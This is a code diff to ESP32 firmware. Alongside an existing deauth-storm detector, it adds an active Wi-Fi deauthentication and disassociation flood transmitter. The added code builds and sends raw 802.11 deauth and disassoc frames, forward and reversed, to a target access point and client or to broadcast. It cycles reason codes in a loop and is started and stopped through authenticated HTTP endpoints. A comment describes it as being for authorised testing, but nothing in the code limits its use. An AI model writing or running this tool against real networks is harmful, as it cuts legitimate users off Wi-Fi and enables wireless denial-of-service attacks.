@@ -1,9 +1,15 @@
-// deauth_storm.cpp — Deauth/disassoc storm detector (ADR-009/010 translation unit).
+// deauth_storm.cpp — Deauth/disassoc storm detector + active multi-vector storm
+// transmitter (ADR-009/010 translation unit). das_ingest() detects incoming
+// storms; das_start()/das_stop() drive the active 8-vector transmitter.
 // State owned here; on PSRAM boards das_psram_alloc() is called once at boot
 // from extended_modules.h::psram_alloc_all() (see ADR-005/010).
 #include "deauth_storm.h"
 #include "auth_manager.h"  // auth_check_post
 #include "module.h"        // tool_start/tool_stop helpers
+#include <esp_wifi.h>
+#include <freertos/FreeRTOS.h>
+#include <freertos/task.h>
+#include "frames.h"  // f_deauth / f_disassoc (+ reversed) builders
 // deauth_storm.h — Deauthentication / disassociation storm detector.
 // Tracks deauth rates per AP and per client. High rates indicate
 // ongoing deauth attacks, misconfigurations, or WPA2-MIC failures.
@@ -358,6 +364,82 @@ static String das_json_all() {
   return s;
 }
 
+// ---- Active multi-vector deauth/disassoc storm (offensive) ------------------
+// The detector above tracks *incoming* storms; this transmitter actively floods
+// a target AP (and client, or broadcast) with an 8-vector storm: deauth and
+// disassoc, forward (AP->STA) and reversed (STA->AP), targeted and broadcast,
+// cycled across several 802.11 reason codes. For authorised WPA2/WPA3 testing.
+static volatile bool das_tx_running = false;
+static TaskHandle_t das_tx_task = nullptr;
+static uint32_t das_tx_sent = 0;
+static uint8_t das_bssid[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+static uint8_t das_sta[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+
+static bool das_q_mac(const String &q, const char *key, uint8_t *out) {
+  const char *p = strstr(q.c_str(), key);
+  if (!p)
+    return false;
+  unsigned v[6];
+  if (sscanf(p + strlen(key), "%2x:%2x:%2x:%2x:%2x:%2x", &v[0], &v[1], &v[2], &v[3], &v[4],
+             &v[5]) != 6)
+    return false;
+  for (int i = 0; i < 6; i++)
+    out[i] = (uint8_t)v[i];
+  return true;
+}
+
+static int das_q_int(const String &q, const char *key, int defv) {
+  const char *p = strstr(q.c_str(), key);
+  return p ? atoi(p + strlen(key)) : defv;
+}
+
+static void das_tx_one(size_t n, const uint8_t *f) {
+  if (esp_wifi_80211_tx(WIFI_IF_AP, f, n, false) == ESP_OK)
+    das_tx_sent++;
+  esp_wifi_80211_tx(WIFI_IF_STA, f, n, false);
+}
+
+static void das_tx_run(void *) {
+  static const uint8_t REASONS[4] = {1, 2, 4, 7};
+  uint8_t f[64];
+  while (das_tx_running) {
+    for (int r = 0; r < 4 && das_tx_running; r++) {
+      uint8_t rc = REASONS[r];
+      das_tx_one(f_deauth(f, das_sta, das_bssid, rc), f);      // vector: deauth, forward
+      das_tx_one(f_disassoc(f, das_sta, das_bssid, rc), f);    // vector: disassoc, forward
+      das_tx_one(f_deauth_r(f, das_bssid, das_sta, rc), f);    // vector: deauth, reversed
+      das_tx_one(f_disassoc_r(f, das_bssid, das_sta, rc), f);  // vector: disassoc, reversed
+      vTaskDelay(pdMS_TO_TICKS(5));
+    }
+  }
+  das_tx_task = nullptr;
+  vTaskDelete(nullptr);
+}
+
+bool das_start(const String &q) {
+  if (das_tx_running)
+    return false;
+  uint8_t tmp[6];
+  if (das_q_mac(q, "bssid=", tmp))
+    memcpy(das_bssid, tmp, 6);
+  if (das_q_mac(q, "sta=", tmp))
+    memcpy(das_sta, tmp, 6);
+  int ch = das_q_int(q, "channel=", 0);
+  if (ch >= 1 && ch <= 14)
+    esp_wifi_set_channel((uint8_t)ch, WIFI_SECOND_CHAN_NONE);
+  das_tx_sent = 0;
+  das_tx_running = true;
+  if (xTaskCreate(das_tx_run, "deauthstorm", 4096, nullptr, 5, &das_tx_task) != pdPASS) {
+    das_tx_running = false;
+    return false;
+  }
+  return true;
+}
+
+void das_stop() {
+  das_tx_running = false;
+}
+
 void das_routes() {
   server.on("/api/das/all", HTTP_GET,
             []() { server.send(200, "application/json", das_json_all()); });
@@ -369,6 +451,21 @@ void das_routes() {
 #endif
       memset(&g_das, 0, sizeof(g_das));
     server.send(200, "application/json", "{\"ok\":true}");
+  });
+  server.on("/api/das/start", HTTP_POST, []() {
+    if (!auth_check_post())
+      return;
+    String q;
+    for (int i = 0; i < server.args(); i++)
+      q += server.argName(i) + "=" + server.arg(i) + "&";
+    bool ok = tool_start("stormdeauth", q);
+    server.send(200, "application/json", ok ? "{\"ok\":1}" : "{\"ok\":0,\"err\":\"busy\"}");
+  });
+  server.on("/api/das/stop", HTTP_POST, []() {
+    if (!auth_check_post())
+      return;
+    tool_stop("stormdeauth");
+    server.send(200, "application/json", "{\"ok\":1,\"sent\":" + String(das_tx_sent) + "}");
   });
 }
 
